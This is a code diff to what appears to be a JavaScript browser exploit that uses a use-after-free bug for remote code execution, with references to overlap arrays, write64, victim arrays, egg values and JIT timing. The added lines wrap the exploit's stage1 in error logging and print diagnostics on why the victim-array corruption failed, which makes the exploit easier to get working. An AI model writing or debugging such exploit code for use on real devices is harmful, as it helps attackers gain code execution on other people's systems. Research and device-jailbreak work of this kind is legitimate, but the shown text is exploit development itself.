@@ -2768,6 +2768,18 @@ class check_attempt {
         this.write64;
     }
 
+    // Wrap a step so that an exception inside stage1() is logged with its
+    // stack instead of silently rejecting the promise (which the loader
+    // would report as a plain "UAF did not trigger").
+    async runStep(fn) {
+        try {
+            return await fn();
+        } catch (e) {
+            print("[stage1: error] " + (e && e.stack ? e.stack : e), true);
+            return false;
+        }
+    }
+
     stage1() {
         this.overlap_array[0] = {};
         let overlap_array = this.overlap_array;
@@ -3521,10 +3533,28 @@ const device_chipset = {
             if(!got_victim)
             {
                 print("Failed RCE");
+                // --- diagnostics: why did the victim search fail? ---
+                try {
+                    let overlong = 0;
+                    for (let j = 0; j < victim_cursor; j++) {
+                        if (victim_list[j].length > (victim_array_allocation_size*10)) overlong++;
+                    }
+                    print("[diag] check_victim failed: overlong_victims=" + overlong +
+                          " (need >=1), victim_cursor=" + victim_cursor +
+                          ", scan_limit=" + (victim_array_allocation_size*10));
+                    // The UAF overwrite writes egg1/egg2 into the OOB array's
+                    // backing store; if no victim array grew, the UAF never
+                    // fired (or JIT timing was off). Dump a sample of lengths.
+                    let lens = [];
+                    for (let j = 0; j < Math.min(victim_cursor, 10); j++) lens.push(victim_list[j].length);
+                    print("[diag] first victim lengths: " + lens.join(","));
+                } catch (diagErr) {
+                    print("[diag] diagnostics threw: " + diagErr, true);
+                }
                 return false;
             }
             print("RCE success");
-            return this.stage1();
+            return this.runStep(() => this.stage1());
         });
     }  
 }
